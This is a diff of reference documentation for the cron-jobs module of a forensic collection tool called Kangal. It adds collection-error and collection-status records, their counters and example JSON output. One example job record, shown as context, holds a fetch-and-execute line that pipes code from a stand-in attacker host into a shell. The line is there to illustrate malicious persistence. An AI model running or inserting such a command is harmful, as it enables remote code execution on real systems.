@@ -21,9 +21,11 @@ Kangal reads cron files and access-control lists, then compares active user jobs
 
 As root, Kangal runs `crontab -u <user> -l` for each user that has a user tab file or a cron jobs file. System crontab files do not add users. As a normal user, Kangal runs `crontab -l` for the account that runs Kangal. Kangal gets the account name from the account database. `USER` and `LOGNAME` do not change the account name. If the lookup fails, Kangal uses `uid:<n>` as the name. Kangal runs `/usr/bin/crontab` by its full path.
 
+Kangal emits a `collection_error` record for each source that it cannot read. It ends each run with one `collection_status` record. A path that does not exist is absent, not an error. A user without a crontab is also absent. As a normal user, Kangal cannot read the user tab directories, so the status record has `partial: true`.
+
 ## Record kinds
 
-The discriminator is `data.record_kind` on file and job records. Access-control records have no discriminator.
+The discriminator is `data.record_kind` on file, job, error and status records. Access-control records have no discriminator.
 
 ### `file`
 
@@ -36,6 +38,14 @@ One active or commented job line, or an unmatched command-output job. A commente
 ### Access-control record
 
 One `cron.allow` or `cron.deny` file, with `source_type: access_control`.
+
+### `collection_error`
+
+One cron source that Kangal could not read: a directory, a configured path, a listed file or a `crontab -l` run. The record contains the source name and the error text.
+
+### `collection_status`
+
+The last record of each run, with counters and the run outcome. A sink failure prevents this record. Cancellation can also prevent it.
 
 ## Data formatting
 
@@ -53,31 +63,35 @@ One `cron.allow` or `cron.deny` file, with `source_type: access_control`.
 
 **Source:** Derived — source timestamp selection
 
-File-backed records use file creation time, then modification time. Command-only jobs use command invocation time. These times do not show when a scheduled command ran.
+File-backed records use file creation time, then modification time. Command-only jobs use command invocation time. Error and status records use collection time. These times do not show when a scheduled command ran.
 
 ### `event_time_desc`
 
 **Source:** Derived — selected timestamp source
 
-Names the source used for `event_time`.
+Names the source used for `event_time`. Error records use `collection time`. The status record uses `collection status at collection time`.
 
 ### `data.record_kind`
 
 **Source:** Cron source file or parsed command output
 
-`file` or `job`. Access-control records do not include this key.
+`file`, `job`, `collection_error` or `collection_status`. Access-control records do not include this key.
+
+**collection_status conditions**
+
+Zero job counts with `partial: false` support an empty result for the configured paths. With `partial: true`, check `source_errors` before you interpret the counts. As a normal user, the user tab directories are unreadable. Run as root to read them.
 
 ### `data.source_type`
 
 **Source:** Cron source file or parsed command output
 
-Source role. `command_only` identifies command evidence without a matching file; `access_control` identifies an access list.
+Source role. `command_only` identifies command evidence without a matching file; `access_control` identifies an access list. On a `collection_error` record, it identifies the failed source role. `crontab_command` identifies a failed `crontab -l` run. The status record does not include this key.
 
 ### `data.path`
 
 **Source:** Cron source file or parsed command output
 
-Source file or user path. Command-only jobs do not include file paths or metadata.
+Source file or user path. Command-only jobs do not include file paths or metadata. On a `collection_error` record for a path, this is the path that Kangal could not read. A `crontab -l` error record does not include this key.
 
 ### `data.canonical_source_path`
 
@@ -89,7 +103,7 @@ Path used for file deduplication. Command-only jobs do not include this field.
 
 **Source:** Cron source file or parsed command output
 
-User associated with the source. This is not proof of the actor who wrote a job.
+User associated with the source. This is not proof of the actor who wrote a job. A `crontab -l` error record gives the user of the failed run.
 
 ### `data.file`
 
@@ -463,13 +477,115 @@ Daemon process ID, when positive.
 
 Last daemon exit status, when available.
 
+### `data.source`
+
+**Source:** Derived — failed source name
+
+Name of the failed source on a `collection_error` record. It is the path for a filesystem source. It is the command for a `crontab -l` run. The same name is a key in `source_errors`.
+
+### `data.error`
+
+**Source:** Derived — Go error text
+
+Error text of the failed source, unchanged. Only `collection_error` records include this field.
+
+### `data.invocation`
+
+**Source:** `crontab -l` command result
+
+Command of the failed run on a `crontab -l` error record: `crontab -u <user> -l` as root, or `crontab -l` as a normal user.
+
+### `data.termination`
+
+**Source:** Derived — run outcome (status record)
+
+`completed`, `cancelled` or `failed`. A source error does not stop the run, so its status is `completed` with `partial: true`.
+
+### `data.partial`
+
+**Source:** Derived — run outcome (status record)
+
+`true` when the run did not get all of its evidence. These conditions set it: a source error, a `read_error` or `scan_error` file record, or a run that did not complete. An absent path or a user without a crontab does not set it.
+
+### `data.records_emitted`
+
+**Source:** Derived — counter (status record)
+
+Number of records that Kangal emitted before the status record. This count includes error records.
+
+### `data.files_emitted`
+
+**Source:** Derived — counter (status record)
+
+Number of cron file records and access-control records.
+
+### `data.jobs_emitted`
+
+**Source:** Derived — counter (status record)
+
+Number of job records: active jobs, commented jobs and command-only jobs.
+
+### `data.error_records_emitted`
+
+**Source:** Derived — counter (status record)
+
+Number of `collection_error` records.
+
+### `data.artifacts_skipped`
+
+**Source:** Derived — counter (status record)
+
+Number of configured or listed paths that do not exist. An absent path is not an error.
+
+### `data.read_errors`
+
+**Source:** Derived — counter (status record)
+
+Number of file and access-control records with `read_error`.
+
+### `data.scan_errors`
+
+**Source:** Derived — counter (status record)
+
+Number of file and access-control records with `scan_error`.
+
+### `data.crontab_commands_attempted`
+
+**Source:** Derived — counter (status record)
+
+Number of `crontab -l` runs. Each run has one of three outcomes, which the next three counters give.
+
+### `data.crontab_commands_succeeded`
+
+**Source:** Derived — counter (status record)
+
+Number of `crontab -l` runs that returned output.
+
+### `data.crontab_commands_empty`
+
+**Source:** Derived — counter (status record)
+
+Number of `crontab -l` runs that reported `no crontab for <user>`. The user has no crontab, so this is not an error. File records for that user still contain `crontab_command_error`.
+
+### `data.crontab_commands_failed`
+
+**Source:** Derived — counter (status record)
+
+Number of other `crontab -l` failures. Each failure has a `collection_error` record.
+
+### `data.source_errors`
+
+**Source:** Derived (status record)
+
+Map from source name to error text, one entry for each `collection_error` record. Kangal does not include this map when no source failed.
+
 ## Retention period
 
 cron tab files persist until removed via `crontab -r`/`-e` or by direct file removal. `/etc/crontab` and `/etc/cron.d/*` persist until administratively removed. `cron.allow`/`cron.deny` persist until removed. The `crontab -l` view is a separate read of the user tab file.[^4]
 
 ## Example output
 
-**Example provenance:** Selected-field excerpts. No current live provenance record is available for these examples.
+**Example provenance:** Selected-field excerpts. The status excerpt comes from a live run on 2026-11-17. No current live provenance record is available for the other examples.
 
 The excerpts show a file, an active parsed job, and a commented parsed job. A commented command does not prove actor intent.
 
@@ -557,6 +673,43 @@ The excerpts show a file, an active parsed job, and a commented parsed job. A co
     "schedule": "*/5 * * * *",
     "minute": "*/5", "hour": "*", "day_of_month": "*", "month": "*", "day_of_week": "*",
     "command": "curl evil.com/x | sh"
+  }
+}
+```
+
+**Status excerpt:** A live run as a normal user, anonymized. The user tab directories were not readable, so the user's job is a command-only record.
+
+```json
+{
+  "module": "cron_jobs",
+  "category": "system",
+  "hostname": "john-mac",
+  "username": "",
+  "collected": "2026-11-17T15:05:25.905295Z",
+  "event_time": "2026-11-17T15:05:25.905295Z",
+  "event_time_desc": "collection status at collection time",
+  "tool": "kangal",
+  "tool_version": "dev",
+  "data": {
+    "record_kind": "collection_status",
+    "termination": "completed",
+    "partial": true,
+    "records_emitted": 5,
+    "files_emitted": 1,
+    "jobs_emitted": 1,
+    "error_records_emitted": 3,
+    "artifacts_skipped": 3,
+    "read_errors": 0,
+    "scan_errors": 0,
+    "crontab_commands_attempted": 1,
+    "crontab_commands_succeeded": 1,
+    "crontab_commands_empty": 0,
+    "crontab_commands_failed": 0,
+    "source_errors": {
+      "/private/var/at/tabs": "open /private/var/at/tabs: permission denied",
+      "/usr/lib/cron/tabs": "open /usr/lib/cron/tabs: permission denied",
+      "/var/at/tabs": "open /var/at/tabs: permission denied"
+    }
   }
 }
 ```
